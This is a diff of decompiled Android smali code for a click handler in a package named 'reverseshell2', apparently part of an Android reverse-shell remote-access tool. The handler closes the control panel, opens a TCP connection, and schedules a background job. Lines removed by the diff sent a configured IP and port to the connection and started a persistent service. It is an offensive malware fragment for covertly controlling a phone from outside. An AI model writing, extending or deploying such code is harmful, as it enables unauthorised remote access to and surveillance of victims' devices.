@@ -20,18 +20,13 @@
 # instance fields
 .field final synthetic this$0:Lcom/example/reverseshell2/controlPanel;
 
-.field final synthetic val$activity:Landroid/app/Activity;
-
 
 # direct methods
-.method constructor <init>(Lcom/example/reverseshell2/controlPanel;Landroid/app/Activity;)V
+.method constructor <init>(Lcom/example/reverseshell2/controlPanel;)V
     .locals 0
-    .param p1, "this$0"    # Lcom/example/reverseshell2/controlPanel;
 
-    .line 38
+    .line 33
     iput-object p1, p0, Lcom/example/reverseshell2/controlPanel$2;->this$0:Lcom/example/reverseshell2/controlPanel;
-
-    iput-object p2, p0, Lcom/example/reverseshell2/controlPanel$2;->val$activity:Landroid/app/Activity;
 
     invoke-direct {p0}, Ljava/lang/Object;-><init>()V
 
@@ -41,88 +36,44 @@
 
 # virtual methods
 .method public onClick(Landroid/view/View;)V
-    .locals 4
-    .param p1, "view"    # Landroid/view/View;
+    .locals 1
 
-    .line 41
+    .line 36
+    iget-object p1, p0, Lcom/example/reverseshell2/controlPanel$2;->this$0:Lcom/example/reverseshell2/controlPanel;
+
+    invoke-virtual {p1}, Lcom/example/reverseshell2/controlPanel;->finish()V
+
+    .line 37
+    new-instance p1, Lcom/example/reverseshell2/tcpConnection;
+
     iget-object v0, p0, Lcom/example/reverseshell2/controlPanel$2;->this$0:Lcom/example/reverseshell2/controlPanel;
 
-    invoke-virtual {v0}, Lcom/example/reverseshell2/controlPanel;->finish()V
+    invoke-virtual {v0}, Lcom/example/reverseshell2/controlPanel;->getApplicationContext()Landroid/content/Context;
 
-    .line 42
-    new-instance v0, Lcom/example/reverseshell2/tcpConnection;
+    move-result-object v0
 
-    iget-object v1, p0, Lcom/example/reverseshell2/controlPanel$2;->val$activity:Landroid/app/Activity;
+    invoke-direct {p1, v0}, Lcom/example/reverseshell2/tcpConnection;-><init>(Landroid/content/Context;)V
 
-    iget-object v2, p0, Lcom/example/reverseshell2/controlPanel$2;->this$0:Lcom/example/reverseshell2/controlPanel;
+    invoke-virtual {p1}, Lcom/example/reverseshell2/tcpConnection;->start()V
 
-    invoke-virtual {v2}, Lcom/example/reverseshell2/controlPanel;->getApplicationContext()Landroid/content/Context;
+    .line 38
+    new-instance p1, Lcom/example/reverseshell2/functions;
 
-    move-result-object v2
+    iget-object v0, p0, Lcom/example/reverseshell2/controlPanel$2;->this$0:Lcom/example/reverseshell2/controlPanel;
 
-    invoke-direct {v0, v1, v2}, Lcom/example/reverseshell2/tcpConnection;-><init>(Landroid/app/Activity;Landroid/content/Context;)V
+    invoke-virtual {v0}, Lcom/example/reverseshell2/controlPanel;->getApplicationContext()Landroid/content/Context;
 
-    const/4 v1, 0x2
+    move-result-object v0
 
-    new-array v1, v1, [Ljava/lang/String;
+    invoke-direct {p1, v0}, Lcom/example/reverseshell2/functions;-><init>(Landroid/content/Context;)V
 
-    sget-object v2, Lcom/example/reverseshell2/config;->IP:Ljava/lang/String;
+    iget-object v0, p0, Lcom/example/reverseshell2/controlPanel$2;->this$0:Lcom/example/reverseshell2/controlPanel;
 
-    const/4 v3, 0x0
+    invoke-virtual {v0}, Lcom/example/reverseshell2/controlPanel;->getApplicationContext()Landroid/content/Context;
 
-    aput-object v2, v1, v3
+    move-result-object v0
 
-    sget-object v2, Lcom/example/reverseshell2/config;->port:Ljava/lang/String;
+    invoke-virtual {p1, v0}, Lcom/example/reverseshell2/functions;->jobScheduler(Landroid/content/Context;)V
 
-    const/4 v3, 0x1
-
-    aput-object v2, v1, v3
-
-    invoke-virtual {v0, v1}, Lcom/example/reverseshell2/tcpConnection;->execute([Ljava/lang/Object;)Landroid/os/AsyncTask;
-
-    .line 43
-    sget v0, Landroid/os/Build$VERSION;->SDK_INT:I
-
-    const/16 v1, 0x15
-
-    if-lt v0, v1, :cond_0
-
-    .line 44
-    new-instance v0, Lcom/example/reverseshell2/functions;
-
-    iget-object v1, p0, Lcom/example/reverseshell2/controlPanel$2;->val$activity:Landroid/app/Activity;
-
-    invoke-direct {v0, v1}, Lcom/example/reverseshell2/functions;-><init>(Landroid/app/Activity;)V
-
-    iget-object v1, p0, Lcom/example/reverseshell2/controlPanel$2;->this$0:Lcom/example/reverseshell2/controlPanel;
-
-    invoke-virtual {v1}, Lcom/example/reverseshell2/controlPanel;->getApplicationContext()Landroid/content/Context;
-
-    move-result-object v1
-
-    invoke-virtual {v0, v1}, Lcom/example/reverseshell2/functions;->jobScheduler(Landroid/content/Context;)V
-
-    goto :goto_0
-
-    .line 46
-    :cond_0
-    iget-object v0, p0, Lcom/example/reverseshell2/controlPanel$2;->val$activity:Landroid/app/Activity;
-
-    new-instance v1, Landroid/content/Intent;
-
-    iget-object v2, p0, Lcom/example/reverseshell2/controlPanel$2;->this$0:Lcom/example/reverseshell2/controlPanel;
-
-    invoke-virtual {v2}, Lcom/example/reverseshell2/controlPanel;->getApplicationContext()Landroid/content/Context;
-
-    move-result-object v2
-
-    const-class v3, Lcom/example/reverseshell2/mainService;
-
-    invoke-direct {v1, v2, v3}, Landroid/content/Intent;-><init>(Landroid/content/Context;Ljava/lang/Class;)V
-
-    invoke-virtual {v0, v1}, Landroid/app/Activity;->startService(Landroid/content/Intent;)Landroid/content/ComponentName;
-
-    .line 49
-    :goto_0
     return-void
 .end method
